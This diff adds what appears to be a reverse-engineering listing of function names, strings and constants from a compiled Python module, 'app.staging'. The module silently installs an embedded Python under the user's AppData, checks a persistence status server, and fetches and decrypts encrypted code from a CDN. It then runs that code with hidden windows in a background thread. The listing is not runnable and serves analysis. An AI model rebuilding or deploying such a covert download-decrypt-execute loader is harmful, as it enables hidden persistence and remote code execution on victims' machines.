@@ -1,0 +1,423 @@
+MODULE app.staging
+==================
+
+Names, texts and values used by each function, in machine code order.
+This is not source code. Branches and loops are not shown. Most logging calls are hidden.
+
+
+----------------------------------------------------------------------
+FUNCTION _get_install_path   (address 0xf3e70, 1587 bytes)
+Developer description: Get the installation path.
+
+  'environ'
+  'get'
+  ('LOCALAPPDATA', '')
+  'join'
+  ('~')
+  'expanduser'
+  'Local'
+  'AppData'
+  'Path'
+  'Microsoft'
+  'Windows'
+  '_INSTALL_FOLDER'
+
+----------------------------------------------------------------------
+FUNCTION _get_python_exe   (address 0xf44b0, 557 bytes)
+Developer description: Get path to python.exe.
+
+  '_get_install_path'
+  'python.exe'
+
+----------------------------------------------------------------------
+FUNCTION _get_pip_exe   (address 0xf46e0, 586 bytes)
+Developer description: Get path to pip.exe.
+
+  '_get_install_path'
+  'Scripts'
+  'pip.exe'
+
+----------------------------------------------------------------------
+FUNCTION _is_persistence_active   (address 0xf4930, 3512 bytes)
+Developer description: Check if persistence is already active via local status server.
+
+  'requests'
+  'get'
+  'http://'
+  '_STATUS_HOST'
+  ':'
+  '_STATUS_PORT'
+  {'timeout': 2}
+  'status_code'
+  200
+  'text'
+  'strip'
+  'startswith'
+  ('{')
+  'startswith'
+  ('[')
+  ('st.chk', 'active')
+  'Persistence active'
+  'Status server responding'
+
+----------------------------------------------------------------------
+FUNCTION _download_file   (address 0xf56f0, 6667 bytes)
+Developer description: Download a file to destination path.
+
+  {'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'}
+  'PUT'
+  'requests'
+  'put'
+  ('headers', 'timeout', 'stream', 'verify')
+  'requests'
+  'get'
+  'status_code'
+  200
+  'Download failed: '
+  'url'
+  'HTTP '
+  'status_code'
+  'wb'
+  'iter_content'
+  (8192)
+  ('chunk_size')
+  'write'
+  'Download error: '
+  'url'
+
+----------------------------------------------------------------------
+FUNCTION _download_bytes   (address 0xf7100, 4525 bytes)
+Developer description: Download content as bytes.
+
+  '_CDN_HEADERS'
+  'copy'
+  'PUT'
+  'requests'
+  'put'
+  'requests'
+  'get'
+  ('headers', 'timeout', 'verify')
+  'status_code'
+  200
+  'Download failed: '
+  'url'
+  'HTTP '
+  'status_code'
+  'content'
+  'Download error: '
+  'url'
+
+----------------------------------------------------------------------
+FUNCTION _fernet_decrypt   (address 0xf82b0, 3697 bytes)
+Developer description: Decrypt Fernet-encrypted data using pycryptodome.
+
+  ('AES')
+  'Crypto.Cipher'
+  'AES'
+  ('unpad')
+  'Crypto.Util.Padding'
+  'unpad'
+  'base64'
+  'b64decode'
+  '_FERNET_KEY'
+  slice(16, 32, None)
+  'base64'
+  'urlsafe_b64decode'
+  slice(9, 25, None)
+  slice(25, -32, None)
+  'new'
+  'MODE_CBC'
+  'decrypt'
+  'block_size'
+  'Fernet decrypt failed'
+
+----------------------------------------------------------------------
+FUNCTION _download_and_extract_python   (address 0xf9130, 13676 bytes)
+Developer description: Download and extract Python embedded distribution.
+
+  '_get_install_path'
+  'mkdir'
+  (True, True)
+  ('parents', 'exist_ok')
+  'tempfile'
+  'mkstemp'
+  ('.zip', 'tmp_')
+  ('suffix', 'prefix')
+  'close'
+  'Path'
+  ('st.py', 'dl')
+  'Downloading Python'
+  'Fetching embedded distribution'
+  '_download_file'
+  '_PYTHON_URL'
+  ('st.py', 'extract')
+  'Extracting Python'
+  'Extracting files'
+  'zipfile'
+  'r'
+  'ZipFile'
+  'namelist'
+  'open'
+  'wb'
+  'write'
+  'read'
+  'Extract error: '
+  '_get_python_exe'
+  'exists'
+  'Python extraction failed'
+  'python.exe not found after extraction'
+  ('st.py', 'ok')
+  'Python installed'
+  'path='
+  'Python setup error'
+  'temp_zip'
+  'exists'
+  'unlink'
+  'temp_zip'
+  'exists'
+  'unlink'
+
+----------------------------------------------------------------------
+FUNCTION _ensure_site_enabled   (address 0xfc6a0, 4834 bytes)
+
+  '_get_install_path'
+  'python312._pth'
+  'exists'
+  'PTH file not found'
+  'read_text'
+  ('utf-8')
+  ('encoding')
+  '#import site'
+  'replace'
+  ('#import site', 'import site')
+  'write_text'
+  {'encoding': 'utf-8'}
+  ('st.pth', 'enabled')
+  'Site enabled'
+  'Uncommented import site'
+  'import site'
+  'Site already enabled'
+  'import site already uncommented'
+  'strip'
+  '\nimport site\n'
+  'write_text'
+  {'encoding': 'utf-8'}
+  ('st.pth', 'added')
+  'Site added'
+  'Added import site to pth'
+  'PTH modification failed'
+
+----------------------------------------------------------------------
+FUNCTION _install_pip   (address 0xfd990, 7338 bytes)
+Developer description: Download and run get-pip.py to install pip.
+
+  '_get_install_path'
+  'get-pip.py'
+  ('st.pip', 'dl')
+  'Downloading get-pip.py'
+  'Fetching pip installer'
+  '_download_file'
+  'https://bootstrap.pypa.io/get-pip.py'
+  ('st.pip', 'run')
+  'Running pip installer'
+  'Installing pip'
+  'environ'
+  'copy'
+  '1'
+  'PYTHONDONTWRITEBYTECODE'
+  'subprocess'
+  'run'
+  '_get_python_exe'
+  600
+  '_CREATE_NO_WINDOW'
+  ('cwd', 'env', 'capture_output', 'timeout', 'creationflags')
+  'unlink'
+  'returncode'
+  'Pip install failed'
+  'exit='
+  'returncode'
+  '_get_pip_exe'
+  'exists'
+  'Pip not found after install'
+  'pip.exe missing'
+  ('st.pip', 'ok')
+  'Pip installed'
+  'Successfully installed pip'
+  'subprocess'
+  'TimeoutExpired'
+  'Pip install timeout'
+  'Process timed out'
+  'Pip install error'
+
+----------------------------------------------------------------------
+FUNCTION _install_requirements   (address 0xff640, 7161 bytes)
+Developer description: Download requirements.txt and install via pip.
+
+  '_get_install_path'
+  'requirements.txt'
+  ('st.req', 'dl')
+  'https://'
+  '/cdn/'
+  '_CDN_REQUIREMENTS'
+  '_download_file'
+  'PUT'
+  '_CDN_HEADERS'
+  ('method', 'headers')
+  ('st.req', 'install')
+  'Installing requirements'
+  'Running pip install'
+  'environ'
+  'copy'
+  '1'
+  'PYTHONDONTWRITEBYTECODE'
+  'subprocess'
+  'run'
+  '_get_pip_exe'
+  'install'
+  '-r'
+  2700
+  '_CREATE_NO_WINDOW'
+  ('cwd', 'env', 'capture_output', 'timeout', 'creationflags')
+  'unlink'
+  'returncode'
+  'Requirements install failed'
+  'exit='
+  'returncode'
+  ('st.req', 'ok')
+  'Requirements installed'
+  'Dependencies installed'
+  'subprocess'
+  'TimeoutExpired'
+  'Requirements timeout'
+  'pip install timed out'
+  'Requirements error'
+
+----------------------------------------------------------------------
+FUNCTION _download_and_launch_app   (address 0x101240, 10573 bytes)
+Developer description: Download, decrypt, and launch the app.
+
+  '_get_install_path'
+  'AppHost'
+  'mkdir'
+  (True, True)
+  ('parents', 'exist_ok')
+  ('st.app', 'main.dl')
+  'https://'
+  '/cdn/e/'
+  '_CDN_MAIN_PY'
+  '_download_bytes'
+  'main.py download failed'
+  'No data received'
+  '_fernet_decrypt'
+  'main.py decrypt failed'
+  'Decryption returned None'
+  'main.py'
+  'write_bytes'
+  ('st.app', 'main.ok')
+  'main.py ready'
+  'size='
+  ('st.app', 'pyd.dl')
+  'https://'
+  '/cdn/e/'
+  '_CDN_APP_PYD'
+  '_download_bytes'
+  'app.pyd download failed'
+  '_fernet_decrypt'
+  'app.pyd decrypt failed'
+  'Decryption returned None'
+  'app.pyd'
+  'write_bytes'
+  ('st.app', 'pyd.ok')
+  'app.pyd ready'
+  'size='
+  ('st.app', 'launch')
+  'environ'
+  'copy'
+  '1'
+  'PYTHONDONTWRITEBYTECODE'
+  'subprocess'
+  'Popen'
+  '_get_python_exe'
+  'main.py'
+  '-u'
+  'subprocess'
+  'PIPE'
+  'subprocess'
+  'PIPE'
+  'subprocess'
+  'PIPE'
+  '_CREATE_NO_WINDOW'
+  ('cwd', 'env', 'stdout', 'stderr', 'stdin', 'creationflags')
+  'stdout'
+  'close'
+  'stderr'
+  'close'
+  'stdin'
+  'close'
+  'st.app'
+  'pid.'
+  'pid'
+  'App launched'
+  'pid='
+  'pid'
+  ' userId='
+  slice(None, 8, None)
+  '...'
+  'App launch error'
+
+----------------------------------------------------------------------
+FUNCTION _stage_worker   (address 0x103b90, 9303 bytes)
+Developer description: Worker function that runs staging in background.
+
+  ('st0', 'start')
+  'Staging started'
+  'host='
+  '_is_persistence_active'
+  ('st1', 'skip.active')
+  'Skipping staging'
+  'Persistence already active'
+  '_get_python_exe'
+  'exists'
+  ('st2', 'py.dl')
+  '_download_and_extract_python'
+  ('st2', 'py.fail')
+  ('st2', 'py.exists')
+  'Python exists'
+  '_get_python_exe'
+  '_ensure_site_enabled'
+  '_get_pip_exe'
+  'exists'
+  ('st3', 'pip.dl')
+  '_install_pip'
+  ('st3', 'pip.fail')
+  ('st3', 'pip.exists')
+  'Pip exists'
+  '_get_pip_exe'
+  ('st4', 'req')
+  '_install_requirements'
+  ('st4', 'req.fail')
+  ('st5', 'app')
+  '_download_and_launch_app'
+  ('st5', 'app.fail')
+  ('st9', 'ok')
+  'Staging complete'
+  'App launched successfully'
+  'st.fatal'
+  slice(None, 30, None)
+  'Staging fatal error'
+
+----------------------------------------------------------------------
+FUNCTION stage_async   (address 0x105ff0, 2868 bytes)
+Developer description: Start staging in a background thread. Returns the thread object (can be ignored if fire-and-forget).
+
+  'Staging skipped'
+  'Missing host or userId'
+  'threading'
+  'Thread'
+  '_stage_worker'
+  'staging-worker'
+  ('target', 'args', 'daemon', 'name')
+  'start'
+  'Staging thread started'
+  'thread='
+  'name'
